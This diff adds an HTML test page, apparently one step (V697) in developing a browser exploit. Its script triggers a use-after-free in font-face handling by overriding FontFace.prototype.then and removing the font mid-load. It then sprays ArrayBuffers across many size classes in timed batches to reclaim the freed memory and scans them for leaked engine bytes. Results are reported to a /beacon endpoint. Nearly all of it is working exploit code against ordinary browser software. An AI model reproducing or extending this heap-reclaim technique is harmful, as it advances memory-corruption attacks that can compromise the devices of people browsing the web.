@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>V697 CSSFontFace reclaim - full size sweep</title></head>
+<body><pre id="out">V697 - widen the V696 reclaim window: every 16B class 112..512 + 768/1024/2048, K=4, 3 spray batches.</pre>
+<script>
+/* V697  (follow-up to V696; 14.10 reference p563/p564)
+ *
+ * V696 result on 14.20: trigger fires (fired=1, load() RESOLVED) but the
+ * 13-class x8 ArrayBuffer spray never saw engine-written bytes (ALL-CLEAN n=104).
+ * Two possible meanings, and V696 cannot tell them apart:
+ *   (a) the freed CSSFontFace chunk was never reclaimed by an ArrayBuffer, or
+ *   (b) the chunk was reclaimed but the engine continuation no longer writes
+ *       into the object (or writes before we allocate).
+ *
+ * V697 attacks (a): every 16-byte size class from 112 to 512 plus 768/1024/2048,
+ * K=4 each, sprayed in three separate batches:
+ *   batch 0 - inside the FontFace.prototype.then getter, right after the free
+ *             (same instant as V696, tightest window)
+ *   batch 1 - setTimeout(0) after the getter returns, i.e. after the
+ *             continuation finished touching the object
+ *   batch 2 - setTimeout(50), late reclaim / reused slot
+ * Buffers stay zero-filled (ArrayBuffer contract) so any non-zero byte was
+ * written by the engine. Scans at 60/400/1500 ms report the first non-zero.
+ *
+ * op=free : drop the @font-face + delete the face in the getter (leak case)
+ * op=ctl  : identical allocations, NO removal (control, must stay clean)
+ * op=reset: clear v694/v695/v696/v697 once-guards
+ *
+ * Still one shot per WebProcess: a successful reclaim can wedge load().
+ */
+'use strict';
+var PARAM = {};
+try {
+  var parts = location.search.replace(/^\?/, '').split('&');
+  for (var qi = 0; qi < parts.length; qi++) {
+    if (!parts[qi]) continue;
+    var kv = parts[qi].split('=');
+    PARAM[kv[0]] = decodeURIComponent(kv[1] || '');
+  }
+} catch (e) {}
+
+var MODE = PARAM.op || 'free';
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+
+function st() {
+  try { if (window.localStorage) return window.localStorage; } catch (e) {}
+  try { if (window.sessionStorage) return window.sessionStorage; } catch (e) {}
+  return null;
+}
+var ST = st();
+function stGet(k) { try { return ST ? ST.getItem(k) : null; } catch (e) { return null; } }
+function stSet(k, v) { try { if (ST) ST.setItem(k, v); } catch (e) {} }
+
+function bks(tag, body) {
+  var u = '/beacon/V697-' + tag + '?d=' + encodeURIComponent(String(body == null ? '' : body).slice(0, 900)) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); } catch (e) {}
+}
+function clearOnce() {
+  var n = 0, pref = ['v694c_', 'v695c_', 'v696c_', 'v697c_'];
+  try {
+    var keys = [];
+    for (var k = 0; k < ST.length; k++) keys.push(ST.key(k));
+    for (var j = 0; j < keys.length; j++) {
+      for (var p = 0; p < pref.length; p++) {
+        if (keys[j] && keys[j].indexOf(pref[p]) === 0) { ST.removeItem(keys[j]); n++; break; }
+      }
+    }
+  } catch (e) {}
+  return n;
+}
+
+if (MODE === 'reset' || PARAM.reset === '1') {
+  bks('ORESET', 'cleared=' + clearOnce());
+  say('all guards cleared. Reload the index.');
+  bks('OSTEP', 'op=reset,done=1');
+} else {
+  var onceKey = 'v697c_' + MODE;
+  var once = PARAM.once === '1';
+  var blocked = false;
+  if (once) {
+    if (stGet(onceKey) === '1') blocked = true;
+    else stSet(onceKey, '1');
+  }
+
+  if (blocked) {
+    bks('OBLOCK', 'op=' + MODE);
+    say('BLOCKED (tap RESET)');
+  } else {
+    bks('OBOOT', 'op=' + MODE + ',once=' + (once ? 1 : 0));
+
+    var SIZES = [];
+    for (var sz = 112; sz <= 512; sz += 16) SIZES.push(sz);
+    SIZES.push(768, 1024, 2048);
+    var K = 4;
+    var NB = 3;
+
+    var styleEl = null;
+    var firedHere = false;
+    var done = false;
+    var map = [];
+    var batchDone = [0, 0, 0];
+    var scanIx = 0;
+
+    function hx(v) { return ('0' + v.toString(16)).slice(-2); }
+
+    say('ua=' + navigator.userAgent);
+    say('mode=' + MODE + '  FontFace=' + (typeof window.FontFace));
+    say('remove=' + (MODE === 'free') + '  sizes=' + SIZES.length + ' x ' + K + ' x ' + NB + ' batches');
+
+    function spray(batch) {
+      if (batchDone[batch]) return 0;
+      batchDone[batch] = 1;
+      var n = 0;
+      for (var si = 0; si < SIZES.length; si++) {
+        var size = SIZES[si];
+        for (var k = 0; k < K; k++) {
+          var ab = new ArrayBuffer(size);
+          map.push({ b: batch, size: size, view: new Uint8Array(ab) });
+          n++;
+        }
+      }
+      return n;
+    }
+
+    function setup() {
+      var A = new FontFace('f0', 'local(Helvetica)', { unicodeRange: 'U+0041' });
+      document.fonts.add(A);
+      void A.loaded;
+      window.__alive = [A];
+      styleEl = document.createElement('style');
+      styleEl.textContent = "@font-face { font-family: s0; src: local(Arial); unicode-range: U+0042; }";
+      document.head.appendChild(styleEl);
+      bks('SETUP', 'remove=' + (MODE === 'free'));
+      firedHere = false;
+      Object.defineProperty(FontFace.prototype, 'then', {
+        configurable: true,
+        get: function () {
+          if (firedHere) return undefined;
+          firedHere = true;
+          if (MODE === 'free') {
+            if (styleEl) { styleEl.remove(); styleEl.textContent = ''; styleEl = null; }
+            try { document.fonts.delete(this); } catch (e) {}
+            try { document.body.offsetHeight; } catch (e) {}
+          }
+          var n0 = spray(0);
+          if (MODE === 'free') { try { document.fonts.check('1em s0'); } catch (e) {} }
+          bks('BATCH', 'b=0,n=' + n0 + ',fired=' + (firedHere ? 1 : 0));
+          setTimeout(function () { bks('BATCH', 'b=1,n=' + spray(1)); }, 0);
+          setTimeout(function () { bks('BATCH', 'b=2,n=' + spray(2)); }, 50);
+          return undefined;
+        },
+        set: function () {}
+      });
+      bks('LOAD-CALLED', 'remove=' + (MODE === 'free'));
+      document.fonts.load('1em f0, s0', 'AB').then(function () { bks('RESOLVED', 'remove=' + (MODE === 'free')); }, function (e) { bks('REJECTED', String(e && e.name)); });
+      setTimeout(scan, 60);
+      setTimeout(scan, 400);
+      setTimeout(scan, 1500);
+      setTimeout(function () {
+        if (done) return;
+        done = true;
+        bks('NOSCAN', 'fired=' + (firedHere ? 1 : 0) + ',n=' + map.length + ',batches=' + batchDone.join('/'));
+      }, 3000);
+    }
+
+    function scan() {
+      if (done || !map.length) return;
+      var out = [];
+      var batchesSeen = {};
+      for (var i = 0; i < map.length; i++) {
+        var v = map[i].view, n = 0, first = -1;
+        for (var j = 0; j < v.length; j++) if (v[j] !== 0) { n++; if (first < 0) first = j; }
+        if (n) {
+          var s = '';
+          var stop = Math.min(v.length, first + 40);
+          for (var j = first; j < stop; j++) s += hx(v[j]);
+          out.push('b' + map[i].b + '-s' + map[i].size + '-o' + first + '-n' + n + '-' + s);
+          batchesSeen[map[i].b] = 1;
+        }
+      }
+      if (!out.length) {
+        scanIx++;
+        if (scanIx >= 3) {
+          done = true;
+          bks('ALL-CLEAN', 'n=' + map.length + ',fired=' + (firedHere ? 1 : 0) + ',remove=' + (MODE === 'free') + ',batches=' + batchDone.join('/'));
+          say('ALL-CLEAN (' + map.length + ')');
+          bks('OSTEP', 'op=' + MODE + ',done=1');
+        }
+        return;
+      }
+      done = true;
+      bks('HIT', 'batches=' + Object.keys(batchesSeen).join('') + '_' + out.join('_').slice(0, 850));
+      say('HIT: ' + out.join(' '));
+      bks('OSTEP', 'op=' + MODE + ',done=1');
+    }
+
+    function run() {
+      try { setup(); } catch (e) { bks('SETUP-ERR', String(e && e.name) + ':' + String(e && e.message).slice(0, 60)); bks('OSTEP', 'op=' + MODE + ',done=1'); }
+    }
+    if (document.readyState === 'complete' || document.readyState === 'interactive') setTimeout(run, 0);
+    else document.addEventListener('DOMContentLoaded', run);
+  }
+}
+</script>
+</body></html>
